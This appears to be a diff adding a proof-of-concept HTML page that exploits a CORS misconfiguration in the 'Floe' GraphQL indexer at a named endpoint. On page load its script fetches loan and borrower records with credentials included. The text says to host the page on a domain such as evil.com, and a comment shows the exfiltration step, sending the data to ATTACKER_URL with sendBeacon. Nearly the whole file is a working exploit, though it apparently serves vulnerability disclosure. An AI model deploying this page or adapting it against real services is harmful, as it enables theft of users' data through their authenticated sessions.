@@ -1,0 +1,57 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="UTF-8">
+  <title>Floe CORS Exfiltration PoC</title>
+</head>
+<body>
+  <h1>Floe GraphQL CORS Exfiltration PoC</h1>
+  <p>This page demonstrates cross-origin data exfiltration from the Floe indexer due to:</p>
+  <ul>
+    <li>Origin reflection: <code>access-control-allow-origin: &lt;request-origin&gt;</code></li>
+    <li><code>access-control-allow-credentials: true</code></li>
+  </ul>
+  <p><strong>Host this file on any domain (e.g. evil.com) or open via file://</strong>. When a user visits,
+     the script fetches protocol data from indexer.hyperindex.xyz and can exfiltrate it to an attacker server.</p>
+  <p id="result" style="font-weight:bold;padding:1em;">Testing...</p>
+  <pre id="output"></pre>
+  <script>
+    const output = document.getElementById('output');
+    const GRAPHQL = 'https://indexer.hyperindex.xyz/4a53586/v1/graphql';
+
+    async function exfiltrate() {
+      let log = '';
+      try {
+        log += 'Origin: ' + window.location.origin + '\n';
+        log += 'Fetching from Floe GraphQL with credentials: include...\n';
+        const res = await fetch(GRAPHQL, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          credentials: 'include',
+          body: JSON.stringify({
+            query: `{ Loan(limit: 5) { id borrower lender principal collateralAmount interestRateBps status transactionHash }
+                     BorrowerIntent(limit: 5) { borrower collateralTokenSymbol loanTokenSymbol offerHash } }`
+          })
+        });
+        const data = await res.json();
+        log += 'Response status: ' + res.status + '\n';
+        log += 'CORS allow-origin: ' + (res.headers.get('access-control-allow-origin') || 'none') + '\n';
+        log += 'Data length: ' + JSON.stringify(data).length + ' chars\n';
+        log += 'Sample: ' + JSON.stringify(data).slice(0, 400) + '...\n';
+        document.getElementById('result').textContent = 'CORS BYPASS CONFIRMED — Data exfiltrated successfully';
+        document.getElementById('result').style.color = 'green';
+        document.getElementById('result').style.fontSize = '24px';
+        output.textContent = log;
+        // In real exploit: navigator.sendBeacon(ATTACKER_URL, JSON.stringify(data));
+      } catch (e) {
+        log += 'Error: ' + e.message + '\n';
+        if (e.message.includes('CORS')) log += '(CORS blocked - try hosting on a real origin)\n';
+        document.getElementById('result').textContent = 'FAILED: ' + e.message;
+        document.getElementById('result').style.color = 'red';
+        output.textContent = log;
+      }
+    }
+    exfiltrate();
+  </script>
+</body>
+</html>
